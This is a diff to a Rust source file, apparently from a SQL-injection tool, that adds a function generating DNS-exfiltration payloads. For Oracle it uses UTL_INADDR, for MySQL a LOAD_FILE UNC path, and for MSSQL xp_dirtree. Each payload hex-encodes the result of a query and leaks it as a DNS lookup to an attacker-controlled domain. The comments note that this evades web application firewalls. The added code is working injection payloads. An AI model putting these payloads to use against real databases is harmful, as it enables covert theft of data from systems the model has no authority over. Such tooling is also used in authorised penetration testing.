@@ -39,6 +39,17 @@ pub struct Dialect {
     pub dbms: Dbms,
 }
 
+/// A DNS-exfiltration payload, returned by [`Dialect::dns_exfil_payload`]: how
+/// it must be woven into the request.
+#[derive(Debug, Clone, PartialEq, Eq)]
+pub enum DnsPayload {
+    /// A boolean expression, usable directly where any other inline
+    /// condition is (e.g. appended after `AND`).
+    Inline(String),
+    /// A second statement; the caller prefixes it with `;`.
+    Stacked(String),
+}
+
 impl Dialect {
     pub fn for_dbms(dbms: Dbms) -> Self {
         Dialect { dbms }
@@ -212,6 +223,37 @@ impl Dialect {
     pub fn stacked_cond_sleep(&self, cond: &str, secs: u32) -> Option<String> {
         match self.dbms {
             Dbms::MsSql => Some(format!("IF ({cond}) WAITFOR DELAY '0:0:{secs}'")),
+            _ => None,
+        }
+    }
+
+    /// A DNS-exfiltration payload for `expr`: the back-end hex-encodes `expr`
+    /// itself (so the result is always hostname-safe) and resolves
+    /// `<hex>.{domain}`, letting an authoritative resolver for `domain` (an
+    /// operator-controlled [`crate::dns`] collector) read the value out of
+    /// the query it receives — no response-page or timing oracle needed, and
+    /// it survives most WAFs since nothing abnormal reaches the HTTP layer.
+    ///
+    /// [`DnsPayload::Inline`] is a boolean expression to embed in the existing
+    /// statement (Oracle's `UTL_INADDR`, MySQL's `LOAD_FILE` UNC path — the
+    /// latter needs `FILE` privilege, no `secure_file_priv` restriction, and a
+    /// Windows host, same as sqlmap's). [`DnsPayload::Stacked`] is a second
+    /// statement the caller prefixes with `;` (MSSQL's `xp_dirtree`, a
+    /// procedure call, not embeddable inside a `WHERE` clause). Returns `None`
+    /// where no such primitive exists (PostgreSQL would need `COPY ... TO
+    /// PROGRAM` plus an OS `nslookup`, too fragile/platform-specific to rely
+    /// on; SQLite has no network primitive at all).
+    pub fn dns_exfil_payload(&self, expr: &str, domain: &str) -> Option<DnsPayload> {
+        match self.dbms {
+            Dbms::Oracle => Some(DnsPayload::Inline(format!(
+                "(SELECT UTL_INADDR.get_host_address(RAWTOHEX(UTL_RAW.CAST_TO_RAW(({expr})))||'.'||'{domain}') FROM dual) IS NOT NULL"
+            ))),
+            Dbms::MySql => Some(DnsPayload::Inline(format!(
+                "(SELECT LOAD_FILE(CONCAT(CHAR(92),CHAR(92),HEX(({expr})),'.','{domain}',CHAR(92),CHAR(97)))) IS NOT NULL"
+            ))),
+            Dbms::MsSql => Some(DnsPayload::Stacked(format!(
+                "EXEC master..xp_dirtree CHAR(92)+CHAR(92)+CONVERT(VARCHAR(8000),CAST(({expr}) AS VARBINARY(8000)),2)+'.{domain}'+CHAR(92)+CHAR(97)"
+            ))),
             _ => None,
         }
     }
